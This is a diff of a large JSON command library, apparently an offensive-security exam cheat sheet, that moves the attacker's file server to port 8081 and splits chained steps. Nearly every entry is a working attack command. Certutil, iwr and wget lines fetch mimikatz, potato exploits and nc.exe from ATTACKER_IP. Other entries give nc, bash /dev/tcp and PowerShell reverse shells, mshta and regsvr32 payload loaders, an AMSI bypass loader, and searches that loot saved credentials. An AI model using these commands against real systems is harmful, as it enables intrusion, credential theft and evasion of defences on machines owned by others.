-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/mimikatz.exe C:\\Windows\\Temp\\mk.exe",
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/mimikatz.exe C:\\Windows\\Temp\\mk.exe",
     "section": "DUMP",
     "route": "SYSTEM",
     "explanation": "Pull mimikatz from your ~/evil server",
     "shell": "cmd"
    },
    {
-    "cmd": "iwr http://ATTACKER_IP/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe",
+    "cmd": "iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe",
     "section": "DUMP",
     "route": "SYSTEM",
     "explanation": "Pull mimikatz from your ~/evil server",
@@ -15858,14 +15844,24 @@
   ],
   "seeAlso": [
    {
+    "id": "v3-wpe-0",
+    "title": "Windows situational awareness",
+    "why": "whoami /all, local.txt, the full read"
+   },
+   {
     "id": "v4-ad-lowpriv",
     "title": "Low-priv domain user: local.txt, loot, then spray & Kerberoast",
-    "why": "local or domain user"
+    "why": "low-priv domain user: loot, spray, Kerberoast"
+   },
+   {
+    "id": "v3-sa-39",
+    "title": "Token & privilege abuse (Potatoes)",
+    "why": "SeImpersonatePrivilege"
    },
    {
     "id": "v3-sa-postwin",
-    "title": "Local admin on this host — SYSTEM, flag, dump, spray",
-    "why": "local admin"
+    "title": "Admin on this host — proof, dump, loot, spray",
+    "why": "admin or SYSTEM: proof, dump, spray"
    },
    {
     "id": "v4-ad-takeover",
@@ -15908,33 +15904,26 @@
     "section": "ON THE BOX"
    },
    {
-    "cmd": "type \"<PATH>\"; whoami; hostname; ipconfig",
+    "cmd": "cmd /c \"type <PATH> & whoami & hostname & ipconfig\"",
     "explanation": "Local.txt scores now, as a user: flag, user, host and IP in one screenshot",
-    "section": "ON THE BOX",
-    "shell": "ps"
-   },
-   {
-    "cmd": "type \"<PATH>\" & whoami & hostname & ipconfig",
-    "explanation": "Local.txt scores now, as a user: flag, user, host and IP in one screenshot",
-    "section": "ON THE BOX",
-    "shell": "cmd"
+    "section": "ON THE BOX"
    },
    {
     "cmd": "cmd /c \"cmdkey /list & dir /s /b C:\\Users\\*.txt C:\\Users\\*.xml C:\\Users\\*.kdbx C:\\Users\\*.config C:\\Users\\*.ps1 2>nul | findstr /v AppData\"",
     "explanation": "What a user can read. Saved credentials, notes, configs, KeePass files and scripts in every profile you can open. This is where the next account is written down. Wrapped in cmd /c so it runs from cmd and from an evil-winrm / PowerShell prompt",
     "section": "ON THE BOX"
+   },
+   {
+    "cmd": "powershell -c \"iwr http://<KALI_IP>:8081/winPEASx64.exe -OutFile C:\\Users\\Public\\wp.exe\"",
+    "explanation": "Pull winPEAS from ~/evil (python3 -m http.server 8081 on Kali). Runs from cmd and from evil-winrm",
+    "section": "ON THE BOX"
    }
   ],
   "alternatives": [
    {
-    "cmd": "whoami /priv",
-    "explanation": "SeImpersonatePrivilege (service accounts, IIS, MSSQL): PrintSpoofer or GodPotato gives SYSTEM in one command - go to Windows Privilege Escalation now",
-    "section": "ON THE BOX"
-   },
-   {
-    "cmd": "powershell -ep bypass -c \"iwr http://<KALI_IP>/winPEASx64.exe -o C:\\\\Users\\\\Public\\\\wp.exe; C:\\\\Users\\\\Public\\\\wp.exe quiet\"",
-    "explanation": "Start winPEAS as the user and read it against the Windows Privilege Escalation tab while the Kali steps below run. Services, scheduled tasks, AlwaysInstallElevated, unquoted paths",
-    "section": "ON THE BOX"
+    "section": "ON THE BOX",
+    "cmd": "C:\\Users\\Public\\wp.exe quiet",
+    "explanation": "Start winPEAS as the user and read it against the Windows Privilege Escalation tab while the Kali steps below run. Services, scheduled tasks, AlwaysInstallElevated, unquoted paths"
    },
    {
     "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
@@ -16192,7 +16181,7 @@
     "explanation": "On the box. SeImpersonatePrivilege (or SeAssignPrimaryTokenPrivilege) in the list - Enabled or Disabled, both count - is the green light. Absent means the potatoes do not apply at all"
    },
    {
-    "cmd": "cd ~/evil && sudo python3 -m http.server 80",
+    "cmd": "cd ~/evil && python3 -m http.server 8081",
     "explanation": "On KALI, first terminal. certutil's ERROR_WINHTTP_CANNOT_CONNECT means this was not running. ~/evil already holds PrintSpoofer64.exe, GodPotato-NET4.exe and nc.exe",
     "env": "kali"
    },
@@ -16202,8 +16191,8 @@
     "env": "kali"
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/PrintSpoofer64.exe C:\\Windows\\Temp\\ps.exe && certutil -urlcache -f http://ATTACKER_IP/nc.exe C:\\Windows\\Temp\\nc.exe",
-    "explanation": "On the box: the potato and nc.exe. nc.exe is the payload - no msfvenom, no rev.exe to build. If certutil is blocked: powershell -c \"iwr http://ATTACKER_IP/nc.exe -o C:\\Windows\\Temp\\nc.exe\""
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/PrintSpoofer64.exe C:\\Windows\\Temp\\ps.exe",
+    "explanation": "On the box: the potato and nc.exe. nc.exe is the payload - no msfvenom, no rev.exe to build. If certutil is blocked: powershell -c \"iwr http://ATTACKER_IP:8081/nc.exe -o C:\\Windows\\Temp\\nc.exe\""
    }
   ],
   "links": [
@@ -16287,12 +16276,20 @@
   ],
   "alternatives": [
    {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/nc.exe C:\\Windows\\Temp\\nc.exe",
+    "explanation": "nc.exe, the payload the potato runs"
+   },
+   {
     "cmd": "C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
     "explanation": "PrintSpoofer, Win10 / Server 2016-2019: runs nc.exe as SYSTEM, your listener gets the shell. Use -c with a callback, not -i: -i only works from a real console and hangs over WinRM or a web shell"
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/GodPotato-NET4.exe C:\\Windows\\Temp\\gp.exe && C:\\Windows\\Temp\\gp.exe -cmd \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/GodPotato-NET4.exe C:\\Windows\\Temp\\gp.exe",
     "explanation": "GodPotato, Server 2022 / Win11 / anything where PrintSpoofer says the spooler is off or fails. Needs .NET 4 - which every modern build has"
+   },
+   {
+    "cmd": "C:\\Windows\\Temp\\gp.exe -cmd \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
+    "explanation": "Run it with nc -lvnp 443 waiting on Kali"
    },
    {
     "cmd": "C:\\Windows\\Temp\\ps.exe -i -c cmd",
@@ -16600,8 +16597,8 @@
     "explanation": "Instant situational awareness in one line before you transfer anything: privileges, OS, listening ports, services and scheduled tasks"
    },
    {
-    "cmd": "certutil -urlcache -f http://<KALI_IP>/winPEASx64.exe C:\\Windows\\Temp\\wp.exe",
-    "explanation": "On the target. Serve it from Kali first: cp /usr/share/peass/winpeas/winPEASx64.exe . && sudo python3 -m http.server 80"
+    "cmd": "certutil -urlcache -f http://<KALI_IP>:8081/winPEASx64.exe C:\\Windows\\Temp\\wp.exe",
+    "explanation": "On the target. Serve it from Kali first: cp /usr/share/peass/winpeas/winPEASx64.exe . && python3 -m http.server 8081"
    },
    {
     "cmd": "start /b C:\\Windows\\Temp\\wp.exe > C:\\Windows\\Temp\\wp.txt 2>&1",
@@ -16701,16 +16698,20 @@
     "explanation": "Fast mode skips the slow filesystem searches - the right first pass when you are time-boxed; rerun full later"
    },
    {
-    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP/PowerUp.ps1'); Invoke-AllChecks\"",
+    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PowerUp.ps1'); Invoke-AllChecks\"",
     "explanation": "PowerUp Invoke-AllChecks - in-memory, focused on service misconfigs and autologon creds",
     "note": "Fileless, so it often survives where the WinPEAS EXE is caught."
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/Seatbelt.exe C:\\Windows\\Temp\\sb.exe && C:\\Windows\\Temp\\sb.exe -group=all",
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/Seatbelt.exe C:\\Windows\\Temp\\sb.exe",
     "explanation": "Seatbelt -group=all - security-focused host survey"
    },
    {
-    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP/PrivescCheck.ps1'); Invoke-PrivescCheck -Extended\"",
+    "cmd": "C:\\Windows\\Temp\\sb.exe -group=all",
+    "explanation": "Run it"
+   },
+   {
+    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PrivescCheck.ps1'); Invoke-PrivescCheck -Extended\"",
     "explanation": "PrivescCheck -Extended - another in-memory PowerShell check, a good alternative to PowerUp"
    },
    {
@@ -16923,7 +16924,7 @@
     "explanation": "Narrow to localhost-only listeners - these are invisible externally and need forwarding"
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/chisel.exe C:\\Windows\\Temp\\chisel.exe",
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/chisel.exe C:\\Windows\\Temp\\chisel.exe",
     "explanation": "Transfer chisel to the target"
    },
    {
@@ -17707,6 +17708,10 @@
   ],
   "alternatives": [
    {
+    "cmd": "Get-HotFix | Sort-Object InstalledOn",
+    "explanation": "PowerShell fallback for the patch list when wmic is missing or denied"
+   },
+   {
     "cmd": "Get-CimInstance -Class win32_quickfixengineering | Where-Object { $_.Description -eq \"Security Update\" }",
     "explanation": "Which patches are actually installed. Match the exploit to the build before running anything that can crash the box"
    },
@@ -17720,9 +17725,13 @@
     "note": "Run on Kali against a systeminfo you exported; keep the WES database current."
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/exploit.exe C:\\Windows\\Temp\\exploit.exe && C:\\Windows\\Temp\\exploit.exe",
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/exploit.exe C:\\Windows\\Temp\\exploit.exe",
     "explanation": "Transfer and run the chosen kernel exploit",
     "note": "A kernel exploit can blue-screen the box; use a tested build and expect you may need a revert."
+   },
+   {
+    "cmd": "C:\\Windows\\Temp\\exploit.exe",
+    "explanation": "Run it"
    }
   ],
   "install": "windows-exploit-suggester and wesng are not on this Kali: git clone https://github.com/bitsadmin/wesng (python3 wes.py --update, then wes.py sysinfo.txt). Set it up before the exam.",
@@ -17822,16 +17831,9 @@
     "env": "kali"
    },
    {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig | findstr IPv4",
+    "cmd": "cmd /c \"type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig\"",
     "explanation": "proof.txt with whoami, hostname and the IP in one screenshot - before any dump, because a crashed LSASS or a revert takes the box with it",
-    "section": "PROOF",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt; whoami; hostname; ipconfig | findstr IPv4",
-    "explanation": "proof.txt with whoami, hostname and the IP in one screenshot - before any dump, because a crashed LSASS or a revert takes the box with it",
-    "section": "PROOF",
-    "shell": "ps"
+    "section": "PROOF"
    },
    {
     "cmd": "dir /s /b C:\\Users\\proof.txt 2>nul",
@@ -17866,15 +17868,15 @@
     "env": "kali"
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/mimikatz.exe C:\\Windows\\Temp\\mk.exe",
-    "explanation": "Pull mimikatz from ~/evil on Kali (python3 -m http.server 80 there)",
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/mimikatz.exe C:\\Windows\\Temp\\mk.exe",
+    "explanation": "Pull mimikatz from ~/evil on Kali (python3 -m http.server 8081 there)",
     "section": "DUMP",
     "route": "A shell on the box",
     "shell": "cmd"
    },
    {
-    "cmd": "iwr http://ATTACKER_IP/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe",
-    "explanation": "Pull mimikatz from ~/evil on Kali (python3 -m http.server 80 there)",
+    "cmd": "iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe",
+    "explanation": "Pull mimikatz from ~/evil on Kali (python3 -m http.server 8081 there)",
     "section": "DUMP",
     "route": "A shell on the box",
     "shell": "ps"
@@ -18124,8 +18126,7 @@
     "explanation": "Low-priv user: local.txt sits on your own desktop. Flag, user, host and IP in one screenshot - 10 points, take it before privesc"
    },
    {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig | findstr IPv4",
-    "shell": "cmd",
+    "cmd": "cmd /c \"type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig\"",
     "section": "PROOF.TXT (admin)",
     "explanation": "Admin or SYSTEM: proof.txt is on the Administrator desktop. Same four things in one window"
    }
@@ -18187,12 +18188,6 @@
    }
   ],
   "alternatives": [
-   {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt; whoami; hostname; ipconfig | findstr IPv4",
-    "shell": "ps",
-    "section": "PROOF.TXT (admin)",
-    "explanation": "Admin or SYSTEM: proof.txt is on the Administrator desktop. Same four things in one window"
-   },
    {
     "cmd": "dir /s /b C:\\local.txt C:\\proof.txt 2>nul",
     "shell": "cmd",
@@ -19383,16 +19378,9 @@
     "env": "kali"
    },
    {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig | findstr IPv4",
+    "cmd": "cmd /c \"type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig\"",
     "explanation": "proof.txt with whoami, hostname and the IP in one screenshot - before any dump, because a crashed LSASS or a revert takes the box with it",
-    "section": "PROOF",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt; whoami; hostname; ipconfig | findstr IPv4",
-    "explanation": "proof.txt with whoami, hostname and the IP in one screenshot - before any dump, because a crashed LSASS or a revert takes the box with it",
-    "section": "PROOF",
-    "shell": "ps"
+    "section": "PROOF"
    },
    {
     "cmd": "dir /s /b C:\\Users\\proof.txt 2>nul",
@@ -19427,15 +19415,15 @@
     "env": "kali"
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/mimikatz.exe C:\\Windows\\Temp\\mk.exe",
-    "explanation": "Pull mimikatz from ~/evil on Kali (python3 -m http.server 80 there)",
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/mimikatz.exe C:\\Windows\\Temp\\mk.exe",
+    "explanation": "Pull mimikatz from ~/evil on Kali (python3 -m http.server 8081 there)",
     "section": "DUMP",
     "route": "A shell on the box",
     "shell": "cmd"
    },
    {
-    "cmd": "iwr http://ATTACKER_IP/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe",
-    "explanation": "Pull mimikatz from ~/evil on Kali (python3 -m http.server 80 there)",
+    "cmd": "iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe",
+    "explanation": "Pull mimikatz from ~/evil on Kali (python3 -m http.server 8081 there)",
     "section": "DUMP",
     "route": "A shell on the box",
     "shell": "ps"
@@ -19887,8 +19875,7 @@
     "explanation": "Low-priv user: local.txt sits on your own desktop. Flag, user, host and IP in one screenshot - 10 points, take it before privesc"
    },
    {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig | findstr IPv4",
-    "shell": "cmd",
+    "cmd": "cmd /c \"type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig\"",
     "section": "WINDOWS",
     "explanation": "Admin or SYSTEM: proof.txt is on the Administrator desktop. Same four things in one window"
    }
@@ -19950,12 +19937,6 @@
    }
   ],
   "alternatives": [
-   {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt; whoami; hostname; ipconfig | findstr IPv4",
-    "shell": "ps",
-    "section": "WINDOWS",
-    "explanation": "Admin or SYSTEM: proof.txt is on the Administrator desktop. Same four things in one window"
-   },
    {
     "cmd": "dir /s /b C:\\local.txt C:\\proof.txt 2>nul",
     "shell": "cmd",
@@ -20046,10 +20027,10 @@
   "commands": [
    {
     "cmd": "cp /usr/share/windows-resources/powersploit/Recon/PowerView.ps1 ~/evil/",
-    "explanation": "Step one, on Kali: PowerView into the directory your web server serves (python3 -m http.server 80 in ~/evil)"
+    "explanation": "Step one, on Kali: PowerView into the directory your web server serves (python3 -m http.server 8081 in ~/evil)"
    },
    {
-    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP/PowerView.ps1'); Get-DomainUser\"",
+    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PowerView.ps1'); Get-DomainUser\"",
     "explanation": "Step two, on the host: load it straight into memory from Kali and ask the first question in the same line"
    },
    {
@@ -20704,9 +20685,13 @@
     "note": "Legacy path. Do not mix legacy zips into CE or vice versa."
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/SharpHound.exe C:\\Windows\\Temp\\sh.exe && C:\\Windows\\Temp\\sh.exe -c All",
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/SharpHound.exe C:\\Windows\\Temp\\sh.exe",
     "explanation": "Collect from a Windows foothold instead — gets session data a remote collector cannot",
     "note": "Match the SharpHound version to your BloodHound version: CE and legacy need different builds."
+   },
+   {
+    "cmd": "C:\\Windows\\Temp\\sh.exe -c All",
+    "explanation": "Run it - the zip lands in the current directory"
    },
    {
     "cmd": "bloodhound-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c Session,LoggedOn,LocalAdmin --zip",
@@ -23172,7 +23157,7 @@
     "explanation": "Step one: a SYSTEM shell on the DC. -hashes :'<NTHASH>' in place of the password if that is what you hold"
    },
    {
-    "cmd": "type C:\\\\Users\\\\Administrator\\\\Desktop\\\\proof.txt & whoami & hostname & ipconfig",
+    "cmd": "cmd /c \"type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig\"",
     "explanation": "Step two, in that shell, before anything else: the DC proof with whoami, hostname and the IP in one frame. This is the 20-point screenshot"
    },
    {
@@ -23477,7 +23462,7 @@
     "explanation": "Get a SYSTEM shell on one AD machine with the Administrator hash. Repeat per host, with $IP set to each in turn — note the leading colon before <HASH>"
    },
    {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig",
+    "cmd": "cmd /c \"type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig\"",
     "explanation": "The proof line itself: the flag plus the identity and network context that ties it to this host. Screenshot each host separately"
    }
   ],
@@ -23556,11 +23541,11 @@
   "description": "Methods for transferring tools to Linux targets. Python HTTP server is the go-to. Always have multiple methods ready.",
   "commands": [
    {
-    "cmd": "python3 -m http.server 80",
+    "cmd": "python3 -m http.server 8081",
     "explanation": "Runs on KALI, in the directory holding the file. The target then pulls from you — this is the direction that normally works"
    },
    {
-    "cmd": "wget http://ATTACKER_IP/tool -O /tmp/tool && chmod +x /tmp/tool",
+    "cmd": "wget http://ATTACKER_IP:8081/tool -O /tmp/tool && chmod +x /tmp/tool",
     "explanation": "Runs on the TARGET: pull the file in and make it executable"
    }
   ],
@@ -23605,7 +23590,7 @@
     "explanation": "Your own transfer hub: serves ~/evil, takes uploads, logs each transfer. markserve cheatsheet prints the fetch one-liner per OS with your IP in it"
    },
    {
-    "cmd": "curl http://ATTACKER_IP/tool -o /tmp/tool && chmod +x /tmp/tool",
+    "cmd": "curl http://ATTACKER_IP:8081/tool -o /tmp/tool && chmod +x /tmp/tool",
     "explanation": "Runs on the TARGET. Same direction, for a box with curl but no wget"
    },
    {
@@ -23628,7 +23613,7 @@
     "note": "Requires bash specifically, not sh. A failed connection leaves a zero-byte file rather than an error."
    },
    {
-    "cmd": "cd /home/mark/evil && python3 -m http.server 80",
+    "cmd": "cd /home/mark/evil && python3 -m http.server 8081",
     "explanation": "Runs on KALI. Serve the ~/evil directory, which holds linpeas.sh, nc.exe, agent.exe and the rest"
    }
   ],
@@ -23646,11 +23631,11 @@
   "description": "Certutil, PowerShell, and SMB are the most reliable for Windows. Have all three ready.",
   "commands": [
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/tool.exe C:\\Windows\\Temp\\tool.exe",
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/tool.exe C:\\Windows\\Temp\\tool.exe",
     "explanation": "Runs on the TARGET. certutil, present on effectively every Windows version — the most portable option"
    },
    {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP/tool.exe -OutFile C:\\Windows\\Temp\\tool.exe\"",
+    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/tool.exe -OutFile C:\\Windows\\Temp\\tool.exe\"",
     "explanation": "Runs on the TARGET. Invoke-WebRequest. -OutFile is required, or the response goes to the console instead of to disk"
    },
    {
@@ -23715,11 +23700,11 @@
     "explanation": "Runs on the TARGET. Authenticate to the share first, then copy"
    },
    {
-    "cmd": "bitsadmin /transfer job /download /priority normal http://ATTACKER_IP/shell.exe C:\\Users\\Public\\shell.exe",
+    "cmd": "bitsadmin /transfer job /download /priority normal http://ATTACKER_IP:8081/shell.exe C:\\Users\\Public\\shell.exe",
     "explanation": "Runs on the TARGET. bitsadmin, for older hosts where certutil and PowerShell are restricted"
    },
    {
-    "cmd": "(New-Object System.Net.WebClient).DownloadFile(\"http://ATTACKER_IP/shell.exe\",\"C:\\Users\\Public\\shell.exe\")",
+    "cmd": "(New-Object System.Net.WebClient).DownloadFile(\"http://ATTACKER_IP:8081/shell.exe\",\"C:\\Users\\Public\\shell.exe\")",
     "explanation": "Runs on the TARGET. WebClient, which works on PowerShell versions too old to have Invoke-WebRequest"
    },
    {
@@ -23938,7 +23923,7 @@
   "interpretation": "The listener goes up on Kali first, every time — the most common reason a payload \"does not work\" is that nothing was listening when it fired. Choose the port for egress rather than habit: 443 and 80 leave restrictive networks when 4444 does not. Then choose the language by what is on the target, not by preference, and remember that the bash /dev/tcp form needs bash specifically and a context that actually runs a shell. Quoting is the other half of the problem: these one-liners are full of characters that a web parameter, a cmd.exe wrapper or a log-injection path will mangle, and a mangled payload fails the same way a blocked one does, so when a one-liner dies instantly, suspect the delivery before the technique. A raw callback is also fragile — no job control, no tab completion, and Ctrl+C kills it — so the first thing to do with a new Linux shell is upgrade it, and on Windows prefer the ConPtyShell pair if you can host the script. From a web shell specifically: if nothing lands, it is egress first (try 80), then quoting, then payload type - change one thing at a time, and upgrade the shell the moment it arrives.",
   "alternatives": [
    {
-    "cmd": "echo 'bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1' > ~/evil/s.sh && cd ~/evil && sudo python3 -m http.server 80",
+    "cmd": "echo 'bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1' > ~/evil/s.sh && cd ~/evil && python3 -m http.server 8081",
     "explanation": "Runs on KALI. The no-encoding route from a web shell: host a one-line script, then make the target fetch and pipe it (next line)"
    },
    {
@@ -23962,12 +23947,12 @@
     "explanation": "Runs on a Linux target. Ruby"
    },
    {
-    "cmd": "powershell -c \"IEX(New-Object System.Net.WebClient).DownloadString('http://ATTACKER_IP/powercat.ps1');powercat -c ATTACKER_IP -p 4444 -e cmd\"",
+    "cmd": "powershell -c \"IEX(New-Object System.Net.WebClient).DownloadString('http://ATTACKER_IP:8081/powercat.ps1');powercat -c ATTACKER_IP -p 4444 -e cmd\"",
     "explanation": "Runs on a Windows target. Powercat, a PowerShell netcat — no binary on disk, but the script has to come from your HTTP server",
     "note": "Requires the .ps1 to be reachable on your HTTP server, and these public scripts are the ones AMSI flags most readily."
    },
    {
-    "cmd": "powershell -c \"IEX(New-Object System.Net.WebClient).DownloadString('http://ATTACKER_IP/Invoke-PowerShellTcp.ps1');Invoke-PowerShellTcp -Reverse -IPAddress ATTACKER_IP -Port 4444\"",
+    "cmd": "powershell -c \"IEX(New-Object System.Net.WebClient).DownloadString('http://ATTACKER_IP:8081/Invoke-PowerShellTcp.ps1');Invoke-PowerShellTcp -Reverse -IPAddress ATTACKER_IP -Port 4444\"",
     "explanation": "Runs on a Windows target. Nishang's Invoke-PowerShellTcp, a full interactive PowerShell shell",
     "note": "Same caveat: hosted script, and well known to AMSI."
    },
@@ -23976,7 +23961,7 @@
     "explanation": "Runs on KALI. The listener half of ConPtyShell — start this before the client line below"
    },
    {
-    "cmd": "powershell -c \"IEX(New-Object System.Net.WebClient).DownloadString('http://ATTACKER_IP/Invoke-ConPtyShell.ps1');Invoke-ConPtyShell -RemoteIp ATTACKER_IP -RemotePort 4444 -Rows 40 -Cols 120\"",
+    "cmd": "powershell -c \"IEX(New-Object System.Net.WebClient).DownloadString('http://ATTACKER_IP:8081/Invoke-ConPtyShell.ps1');Invoke-ConPtyShell -RemoteIp ATTACKER_IP -RemotePort 4444 -Rows 40 -Cols 120\"",
     "explanation": "Runs on a Windows target. ConPtyShell, which gives a genuinely interactive Windows shell with tab completion. Pair it with the stty listener above",
     "note": "Only works paired with the stty raw listener. Catching it with a plain nc gives you a garbled terminal."
    }
@@ -24542,12 +24527,21 @@
   "description": "When PowerShell is blocked or monitored, use native Windows binaries to get a shell. LOLBAS techniques + pre-compiled binaries.",
   "commands": [
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/nc.exe C:\\Windows\\Temp\\nc.exe && C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe",
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/nc.exe C:\\Windows\\Temp\\nc.exe",
     "explanation": "Download a netcat build with certutil and run it. The simplest Windows callback, and the one most likely to be caught on disk"
+   },
+   {
+    "cmd": "C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe",
+    "explanation": "Run it with nc -lvnp 443 waiting on Kali"
    },
    {
     "cmd": "start /b C:\\Windows\\Temp\\rev.exe",
     "explanation": "Run a payload already on disk without a console window appearing"
+   },
+   {
+    "cmd": "mshta vbscript:Execute(\"CreateObject(\"\"Wscript.Shell\"\").Run \"\"powershell -ep bypass -c IEX(iwr http://ATTACKER_IP:8081/rev.ps1)\"\", 0:close\")",
+    "explanation": "mshta running VBScript that in turn launches a PowerShell download cradle — no visible window",
+    "note": "Still ends in PowerShell, so anything watching PowerShell still sees it. The quoting here is fragile — doubled quotes are required."
    }
   ],
   "links": [
@@ -24591,12 +24585,7 @@
   "interpretation": "These are LOLBAS techniques, and their value is that the binaries are already present and often permitted, not that they are undetected — on a fully patched host with Defender enabled, several of them are flagged by name and behaviour. Expect the honest outcome on a lab or older machine and treat them as lab and legacy techniques rather than reliable evasion. The specific traps: -e cmd.exe only exists in some netcat builds, so a plain nc that rejects it needs a different approach; mshta and regsvr32 both require you to host the payload file and both have fiddly quoting that fails silently; and the download step succeeding tells you nothing about whether the payload survived on disk. A successful download followed by no callback almost always means the file was removed, not that the shell command was wrong. Write to a directory you know is writable (C:\\Windows\\Temp is the usual choice) and keep in mind that a hidden launcher only hides the window, not the process.",
   "alternatives": [
    {
-    "cmd": "mshta vbscript:Execute(\"CreateObject(\"\"Wscript.Shell\"\").Run \"\"powershell -ep bypass -c IEX(iwr http://ATTACKER_IP/rev.ps1)\"\", 0:close\")",
-    "explanation": "mshta running VBScript that in turn launches a PowerShell download cradle — no visible window",
-    "note": "Still ends in PowerShell, so anything watching PowerShell still sees it. The quoting here is fragile — doubled quotes are required."
-   },
-   {
-    "cmd": "regsvr32 /s /n /u /i:http://ATTACKER_IP/shell.sct scrobj.dll",
+    "cmd": "regsvr32 /s /n /u /i:http://ATTACKER_IP:8081/shell.sct scrobj.dll",
     "explanation": "regsvr32 fetching and running a remote scriptlet",
     "note": "Needs the .sct hosted on your server and reachable from the target."
    },
@@ -25080,7 +25069,7 @@
     "explanation": "Runs ON THE PIVOT. Listen on 8080 and relay to the internal host's 80. 172.16.0.10 is a placeholder for the internal target"
    },
    {
-    "cmd": "wget http://ATTACKER_IP/socat -O /tmp/socat && chmod +x /tmp/socat",
+    "cmd": "wget http://ATTACKER_IP:8081/socat -O /tmp/socat && chmod +x /tmp/socat",
     "explanation": "Runs ON THE PIVOT (Linux). Pull a static socat binary across from your Kali HTTP server and make it executable"
    }
   ],
@@ -25840,7 +25829,7 @@
     "explanation": "Compile on Kali for Windows. A binary you compiled yourself has no published hash and no signature of its own"
    },
    {
-    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP/script.ps1')\"",
+    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/script.ps1')\"",
     "explanation": "Runs on the Windows target. Pulls a script from your Kali and runs it without writing it to disk"
    }
   ],
@@ -25881,7 +25870,7 @@
     "note": "mcs is not installed on a default Kali — it comes with mono-devel."
    },
    {
-    "cmd": "python3 -m http.server 80",
+    "cmd": "python3 -m http.server 8081",
     "explanation": "Runs on KALI. Serves the script or binary the target downloads"
    }
   ],
@@ -25899,7 +25888,7 @@
     "explanation": "Paste this into the PowerShell session BEFORE you load PowerView, Rubeus or anything similar. It patches the AMSI state in this process only"
    },
    {
-    "cmd": "powershell -ep bypass -nop -c \"IEX(IWR http://ATTACKER_IP/amsi-bypass.ps1 -UseBasicParsing)\"",
+    "cmd": "powershell -ep bypass -nop -c \"IEX(IWR http://ATTACKER_IP:8081/amsi-bypass.ps1 -UseBasicParsing)\"",
     "explanation": "Load a bypass script from your Kali, with the execution policy flag out of the way"
    }
   ],
@@ -25955,11 +25944,11 @@
